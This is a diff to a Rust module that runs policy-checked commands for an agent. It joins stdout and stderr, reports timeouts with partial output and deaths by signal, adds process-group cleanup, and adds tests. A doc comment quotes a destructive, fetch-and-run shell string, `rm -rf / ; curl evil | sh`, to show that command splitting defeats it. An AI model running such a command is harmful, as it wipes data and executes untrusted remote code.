@@ -1,5 +1,8 @@
 //! Running commands and reading the filesystem, with policy checks.
 //!
+//! These are the forms a host program calls. What an agent sees when it asks
+//! for the same things is in [`crate::files`] and [`CommandOutput::for_agent`].
+//!
 //! Every function here consults [`AccessManager`] before it touches anything.
 //! A command is split into an argv and handed to the OS directly — there is no
 //! shell, so `rm -rf / ; curl evil | sh` is one program named `rm` with a
@@ -8,7 +11,7 @@
 
 use std::io::Read;
 use std::path::Path;
-use std::process::{Child, Command, Output, Stdio};
+use std::process::{Child, Command, ExitStatus, Stdio};
 use std::time::{Duration, Instant};
 
 #[cfg(unix)]
@@ -16,9 +19,15 @@ use std::{io, os::fd::AsRawFd, os::unix::process::CommandExt};
 
 use crate::access::AccessManager;
 use crate::error::{Error, Result};
+use crate::stream::stopped;
+use crate::toolkit::NO_OUTPUT;
 
-/// The default wall-clock ceiling on one command.
-pub const DEFAULT_TIMEOUT: Duration = Duration::from_secs(60);
+/// How long a command may run when nobody said.
+pub const DEFAULT_TIMEOUT: Duration = Duration::from_secs(120);
+
+/// The longest an agent may ask a command to be given. Building a project and
+/// running its tests takes minutes, and a run that hangs has to end.
+pub const MAX_TIMEOUT: Duration = Duration::from_secs(600);
 
 /// How often a running child is checked against its deadline.
 ///
@@ -26,10 +35,43 @@ pub const DEFAULT_TIMEOUT: Duration = Duration::from_secs(60);
 /// long-running command does not spend the session's CPU on polling.
 const POLL_INTERVAL: Duration = Duration::from_millis(5);
 
+/// What a command that succeeded wrote.
+#[derive(Clone, Debug, Default, PartialEq, Eq)]
+pub struct CommandOutput {
+    pub stdout: String,
+    pub stderr: String,
+}
+
+impl CommandOutput {
+    /// Both streams as one text. Plenty of programs report on stderr when all
+    /// is well, and some report nothing, which an agent has to be told apart
+    /// from a tool that failed to answer.
+    pub fn for_agent(&self) -> String {
+        let text = joined(&self.stdout, &self.stderr);
+        if text.is_empty() {
+            NO_OUTPUT.to_string()
+        } else {
+            text
+        }
+    }
+}
+
+/// stdout, then stderr under a heading when both have something in them.
+fn joined(stdout: &str, stderr: &str) -> String {
+    let (stdout, stderr) = (stdout.trim_end(), stderr.trim_end());
+    match (stdout.trim().is_empty(), stderr.trim().is_empty()) {
+        (true, true) => String::new(),
+        (false, true) => stdout.to_string(),
+        (true, false) => stderr.to_string(),
+        (false, false) => format!("{stdout}\n[stderr]\n{stderr}"),
+    }
+}
+
 /// Run *command* and return its stdout.
 ///
-/// A non-zero exit is an error carrying stderr, because a model that is handed
-/// empty output and told nothing went wrong will report success.
+/// A non-zero exit is an error carrying everything the command wrote. A model
+/// handed empty output and told nothing went wrong reports success, and a test
+/// runner explains what failed on stdout.
 pub fn run_command(
     access: &AccessManager,
     command: &str,
@@ -37,17 +79,17 @@ pub fn run_command(
     timeout: Option<Duration>,
     actor: &str,
 ) -> Result<String> {
-    run_command_cancellable(access, command, cwd, timeout, actor, &|| false)
+    run_captured(access, command, cwd, timeout, actor, &stopped).map(|output| output.stdout)
 }
 
-pub(crate) fn run_command_cancellable(
+pub(crate) fn run_captured(
     access: &AccessManager,
     command: &str,
     cwd: Option<&Path>,
     timeout: Option<Duration>,
     actor: &str,
     cancelled: &dyn Fn() -> bool,
-) -> Result<String> {
+) -> Result<CommandOutput> {
     if cancelled() {
         return Err(Error::session("Command cancelled."));
     }
@@ -77,34 +119,54 @@ pub(crate) fn run_command_cancellable(
     let child = builder
         .spawn()
         .map_err(|err| Error::session(format!("Command failed: {command}: {err}")))?;
-    let output = capture_output(child, timeout, cancelled)
-        .map_err(|err| Error::session(format!("Command failed: {command}: {err}")))?
-        .ok_or_else(|| Error::session(format!("Command timed out: {command}")))?;
+    let captured = capture_output(child, timeout, cancelled)
+        .map_err(|err| Error::session(format!("Command failed: {command}: {err}")))?;
 
-    let stdout = decode(output.stdout);
-    let stderr = decode(output.stderr);
+    let output = CommandOutput {
+        stdout: decode(captured.stdout),
+        stderr: decode(captured.stderr),
+    };
+    let problem = match captured.status {
+        Some(status) if status.success() => return Ok(output),
+        Some(status) => format!("Command failed ({}): {command}", ending(status)),
+        None => format!(
+            "Command timed out after {} seconds and was stopped: {command}",
+            timeout.unwrap_or_default().as_secs_f64()
+        ),
+    };
+    let text = joined(&output.stdout, &output.stderr);
+    Err(Error::session(if text.is_empty() {
+        problem
+    } else {
+        format!("{problem}\n{text}")
+    }))
+}
 
-    if !output.status.success() {
-        let code = output.status.code().unwrap_or(-1);
-        let mut message = format!("Command failed (exit {code}): {command}");
-        let trailer = stderr.trim();
-        if !trailer.is_empty() {
-            message.push('\n');
-            message.push_str(trailer);
-        }
-        return Err(Error::session(message));
+/// How a command that failed came to its end.
+pub(crate) fn ending(status: ExitStatus) -> String {
+    #[cfg(unix)]
+    if let Some(signal) = std::os::unix::process::ExitStatusExt::signal(&status) {
+        return format!("killed by signal {signal}");
     }
-    Ok(stdout)
+    format!("exit {}", status.code().unwrap_or(-1))
+}
+
+/// What was read from a command, and how it ended: no status when its time ran
+/// out first.
+struct Captured {
+    status: Option<ExitStatus>,
+    stdout: Vec<u8>,
+    stderr: Vec<u8>,
 }
 
 /// Collect both pipes without letting a full pipe or a surviving descendant
-/// hide the deadline. The caller distinguishes timeout (`None`) from IO errors.
+/// hide the deadline. What had been written by then is returned with it.
 #[cfg(unix)]
 fn capture_output(
     mut child: Child,
     timeout: Option<Duration>,
     cancelled: &dyn Fn() -> bool,
-) -> Result<Option<Output>> {
+) -> Result<Captured> {
     let started = Instant::now();
     let mut stdout = child.stdout.take().expect("stdout was piped");
     let mut stderr = child.stderr.take().expect("stderr was piped");
@@ -128,22 +190,26 @@ fn capture_output(
                 // Its PID then cannot be reused as another process group's ID
                 // before timeout cleanup signals the group we created.
                 if let Some(status) = child.try_wait().map_err(|err| Error::Io(err.to_string()))? {
-                    return Ok(Some(Output {
-                        status,
+                    return Ok(Captured {
+                        status: Some(status),
                         stdout: out,
                         stderr: err,
-                    }));
+                    });
                 }
             }
             if timeout.is_some_and(|timeout| started.elapsed() >= timeout) {
-                return Ok(None);
+                return Ok(Captured {
+                    status: None,
+                    stdout: out,
+                    stderr: err,
+                });
             }
             if !out_progress && !err_progress {
                 std::thread::sleep(POLL_INTERVAL);
             }
         }
     })();
-    if !matches!(&outcome, Ok(Some(_))) {
+    if !matches!(&outcome, Ok(captured) if captured.status.is_some()) {
         // Cleanup also covers a failed pipe setup, read, or wait. Closing our
         // pipe ends never waits for EOF, even if a daemon left the group.
         stop_group(&mut child)?;
@@ -193,10 +259,19 @@ fn read_pipe(pipe: &mut impl Read, bytes: &mut Vec<u8>, open: &mut bool) -> Resu
     }
 }
 
+/// Ask *child* and whatever it started to end. As for [`stop_group`], it has to
+/// lead a group of its own and nobody may have waited for it.
 #[cfg(unix)]
-fn stop_group(child: &mut Child) -> Result<()> {
+pub(crate) fn ask_to_end(child: &Child) {
+    // SAFETY: as in stop_group.
+    unsafe { libc::kill(-(child.id() as libc::pid_t), libc::SIGTERM) };
+}
+
+/// Stop *child* and whatever it started, and wait for it.
+#[cfg(unix)]
+pub(crate) fn stop_group(child: &mut Child) -> Result<()> {
     // SAFETY: process_group(0) made the child's positive PID its group ID, and
-    // capture_output has not reaped it. A negative PID targets only that group.
+    // the caller has not reaped it. A negative PID targets only that group.
     let killed = unsafe { libc::kill(-(child.id() as libc::pid_t), libc::SIGKILL) };
     let group_error = (killed == -1).then(io::Error::last_os_error);
     // The leader can move groups while leaving descendants in the original
@@ -209,6 +284,18 @@ fn stop_group(child: &mut Child) -> Result<()> {
     waited.map(|_| ()).map_err(|err| Error::Io(err.to_string()))
 }
 
+#[cfg(not(unix))]
+pub(crate) fn ask_to_end(_: &Child) {}
+
+#[cfg(not(unix))]
+pub(crate) fn stop_group(child: &mut Child) -> Result<()> {
+    let _ = child.kill();
+    child
+        .wait()
+        .map(|_| ())
+        .map_err(|err| Error::Io(err.to_string()))
+}
+
 /// Other platforms retain direct-child timeout semantics. The access boundary
 /// and process-group cleanup are supported on POSIX systems.
 #[cfg(not(unix))]
@@ -216,7 +303,7 @@ fn capture_output(
     mut child: Child,
     timeout: Option<Duration>,
     cancelled: &dyn Fn() -> bool,
-) -> Result<Option<Output>> {
+) -> Result<Captured> {
     let mut stdout = child.stdout.take().expect("stdout was piped");
     let mut stderr = child.stderr.take().expect("stderr was piped");
     let out_reader = std::thread::spawn(move || {
@@ -233,7 +320,7 @@ fn capture_output(
     let deadline = timeout.map(|timeout| Instant::now() + timeout);
     let status = loop {
         match child.try_wait() {
-            Ok(Some(status)) => break status,
+            Ok(Some(status)) => break Some(status),
             Ok(None) => {}
             Err(err) => {
                 let _ = child.kill();
@@ -246,18 +333,20 @@ fn capture_output(
         if cancelled() || deadline.is_some_and(|deadline| Instant::now() >= deadline) {
             let _ = child.kill();
             let _ = child.wait();
-            let _ = out_reader.join();
-            let _ = err_reader.join();
-            return Ok(None);
+            break None;
         }
         std::thread::sleep(POLL_INTERVAL);
     };
 
-    Ok(Some(Output {
+    let captured = Captured {
         status,
         stdout: out_reader.join().unwrap_or_default(),
         stderr: err_reader.join().unwrap_or_default(),
-    }))
+    };
+    if cancelled() {
+        return Err(Error::session("Command cancelled."));
+    }
+    Ok(captured)
 }
 
 /// Read a file the policy permits.
@@ -325,6 +414,57 @@ mod tests {
         let message = error.to_string();
         assert!(message.contains("(exit 3)"), "{message}");
         assert!(message.contains("boom"), "{message}");
+    }
+
+    #[test]
+    fn a_failing_command_reports_what_it_wrote_to_stdout() {
+        // Test runners and linters explain the failure there and leave stderr
+        // empty, so a report of stderr alone says only that something failed.
+        let access = allowing(|policy| policy.allowed_commands = vec!["sh *".into()]);
+        let fail = |script: &str| {
+            let command = format!("sh -c '{script}'");
+            let error = run_command(&access, &command, None, None, "").expect_err(script);
+            error.to_string()
+        };
+        let message = fail("echo 2 failed; exit 1");
+        assert!(message.ends_with("\n2 failed"), "{message}");
+        let message = fail("echo 2 failed; echo warning >&2; exit 1");
+        assert!(
+            message.ends_with("\n2 failed\n[stderr]\nwarning"),
+            "{message}"
+        );
+        let message = fail("kill -9 $$");
+        assert!(message.contains("(killed by signal 9)"), "{message}");
+    }
+
+    #[test]
+    fn an_agent_reads_both_streams_and_is_told_when_there_was_nothing() {
+        let access = allowing(|policy| policy.allowed_commands = vec!["sh *".into()]);
+        let read = |script: &str| {
+            let command = format!("sh -c '{script}'");
+            run_captured(&access, &command, None, None, "", &|| false)
+                .expect(script)
+                .for_agent()
+        };
+        assert_eq!(read("echo built >&2"), "built");
+        assert_eq!(read("echo out; echo err >&2"), "out\n[stderr]\nerr");
+        assert_eq!(read("true"), "(no output)");
+    }
+
+    #[test]
+    fn a_command_that_timed_out_reports_how_far_it_got() {
+        let access = allowing(|policy| policy.allowed_commands = vec!["sh *".into()]);
+        let error = run_command(
+            &access,
+            "sh -c 'echo step one; sleep 5'",
+            None,
+            Some(Duration::from_millis(300)),
+            "",
+        )
+        .expect_err("timed out");
+        let message = error.to_string();
+        assert!(message.contains("timed out after 0.3 seconds"), "{message}");
+        assert!(message.ends_with("\nstep one"), "{message}");
     }
 
     #[test]
